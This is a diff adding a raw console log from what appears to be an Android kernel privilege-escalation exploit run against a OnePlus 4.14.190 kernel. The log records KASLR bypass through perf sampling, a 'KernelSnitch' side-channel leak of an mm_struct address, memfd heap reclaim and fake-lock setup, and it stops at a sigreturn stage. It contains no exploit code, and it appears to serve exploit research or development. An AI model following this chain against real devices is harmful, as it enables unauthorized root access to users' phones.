@@ -1,0 +1,125 @@
+[04:37:37.756] [+] preload starting pid=4053
+
+[32m[+] [0mpreload starting pid=4053
+[04:37:37.769] uid_before=2000 gid=2000 euid=2000
+
+[32m[+] [0mstartup context pid=4053 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[32m[+] [0mstartup limits pid=4053 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+[04:37:37.771] [+] startup context pid=4053 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+
+[32m[+] [0mbuild config pid=4053 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+[04:37:37.774] [+] startup limits pid=4053 NoNewPrivs=0 Seccomp=0 Seccomp_filters=?
+
+[32m[+] [0mp0 profile pid=4053 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+[04:37:37.782] [+] build config pid=4053 label=oneplus_guacamole_4.14.190 slide=pselect main=pselect
+
+[04:37:37.784] [+] p0 profile pid=4053 phys_offset=0000000080000000 kernel_phys_load=0000000088080000 delta=0000000008080000 slide_logger=ffffff800a412c90 bootid_data=ffffff800a6eaf68 init_task=ffffff800a41d080 root_tg=ffffff800a637f80 sysctl_bootid=ffffff800a6eaf68
+
+[33m[*] [0mperf sample ip=ffffff9a73382ed0
+[04:37:37.887] [*] perf sample ip=ffffff9a73382ed0
+
+[33m[*] [0mperf sample ip=ffffff9a7337c3e0
+[04:37:37.890] [*] perf sample ip=ffffff9a7337c3e0
+
+[33m[*] [0mperf sample ip=ffffff9a7337e938
+[04:37:37.892] [*] perf sample ip=ffffff9a7337e938
+
+[33m[*] [0mperf sample ip=ffffff9a73283cd4
+[33m[*] [0mperf sample ip=ffffff9a7337e64c
+[04:37:37.896] [*] perf sample ip=ffffff9a73283cd4
+
+[04:37:37.898] [*] perf sample ip=ffffff9a7337e64c
+
+[33m[*] [0mperf sample ip=ffffff9a7337c430
+[04:37:37.899] [*] perf sample ip=ffffff9a7337c430
+
+[33m[*] [0mperf sample ip=ffffff9a73283cd4
+[04:37:37.901] [*] perf sample ip=ffffff9a73283cd4
+
+[33m[*] [0mperf sample ip=ffffff9a733805fc
+[04:37:37.903] [*] perf sample ip=ffffff9a733805fc
+
+[33m[*] [0mperf kaslr head=32752 tail=0 samples=2047
+[04:37:37.904] [*] perf kaslr head=32752 tail=0 samples=2047
+
+[33m[*] [0mperf kaslr votes=624 slide=0000001a6b200000
+[04:37:37.906] [*] perf kaslr votes=624 slide=0000001a6b200000
+
+[32m[+] [0mperf-kaslr-ok pid=4053 base=ffffff9a73280000 slide=0000001a6b200000
+[04:37:37.907] [+] perf-kaslr-ok pid=4053 base=ffffff9a73280000 slide=0000001a6b200000
+
+[33m[*] [0mparameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+[04:37:41.043] [*] parameters cpu (16) mm_struct sz (380) mm slab order (3) thread cnt (8) collisions (6) mte disabled
+
+[33m[*] [0mstart finding collisisons
+[04:37:42.935] [*] start finding collisisons
+
+[33m[*] [0mtarget    0000007732e960e0
+[04:37:42.947] [*] target    0000007732e960e0
+
+[33m[*] [0m  0000006442849a30
+[04:37:44.379] [*]   0000006442849a30
+
+[33m[*] [0m  00000064429c5610
+[04:37:45.279] [*]   00000064429c5610
+
+[33m[*] [0m  0000006442fcf660
+[04:37:46.946] [*]   0000006442fcf660
+
+[33m[*] [0m  000000644422f960
+[04:37:50.464] [*]   000000644422f960
+
+[33m[*] [0m  000000644452b140
+[04:37:51.613] [*]   000000644452b140
+
+[33m[*] [0mfound 5 collisisons
+[04:37:51.616] [*] found 5 collisisons
+
+[33m[*] [0mstart bruteforcing
+[04:37:54.794] [*] start bruteforcing
+
+[33m[*] [0m[  0] start finding mm_struct [ffffff8000000000-ffffff9000000000]
+[33m[*] [0m[  1] start finding mm_struct [ffffffc000000000-ffffffc200000000]
+[33m[*] [0m[  2] start finding mm_struct [ffffff9000000000-ffffffa000000000]
+[33m[*] [0m[  3] start finding mm_struct [ffffffc200000000-ffffffc400000000]
+[33m[*] [0m[  5] start finding mm_struct [ffffffc400000000-ffffffc600000000]
+[33m[*] [0m[  4] start finding mm_struct [ffffffa000000000-ffffffb000000000]
+[33m[*] [0m[  6] start finding mm_struct [ffffffb000000000-ffffffc000000000]
+[33m[*] [0m[  7] start finding mm_struct [ffffffc600000000-ffffffc800000000]
+[04:37:54.802] [*] [  0] start finding mm_struct [ffffff8000000000-ffffff9000000000]
+
+[04:37:54.802] [*] [  1] start finding mm_struct [ffffffc000000000-ffffffc200000000]
+
+[04:37:54.803] [*] [  2] start finding mm_struct [ffffff9000000000-ffffffa000000000]
+
+[04:37:54.803] [*] [  3] start finding mm_struct [ffffffc200000000-ffffffc400000000]
+
+[04:37:54.804] [*] [  5] start finding mm_struct [ffffffc400000000-ffffffc600000000]
+
+[04:37:54.804] [*] [  4] start finding mm_struct [ffffffa000000000-ffffffb000000000]
+
+[04:37:54.805] [*] [  6] start finding mm_struct [ffffffb000000000-ffffffc000000000]
+
+[04:37:54.805] [*] [  7] start finding mm_struct [ffffffc600000000-ffffffc800000000]
+
+[33m[*] [0mKernelSnitch child mm=ffffffc533795780
+[04:37:55.367] [*] KernelSnitch child mm=ffffffc533795780
+
+[33m[*] [0mprepare page base=ffffffc533790000 leaked=ffffffc533795780 mode=0
+[04:37:55.371] [*] prepare page base=ffffffc533790000 leaked=ffffffc533795780 mode=0
+
+[33m[*] [0mprepare reclaim close memfd leak=1407
+[04:37:55.377] [*] prepare reclaim close memfd leak=1407
+
+[33m[*] [0mprepare reclaim sends done
+[04:37:55.380] [*] prepare reclaim sends done
+
+[33m[*] [0mdone
+[04:37:55.383] [*] done
+
+[33m[*] [0mmain route start page_base=ffffffc533790000 fake_lock=ffffffc5337904d0 fake_w0=ffffffc5337913a0
+[04:37:56.674] [*] main route start page_base=ffffffc533790000 fake_lock=ffffffc5337904d0 fake_w0=ffffffc5337913a0
+
+[33m[*] [0msigreturn main fire before
+[04:38:04.681] [*] sigreturn main fire before
+
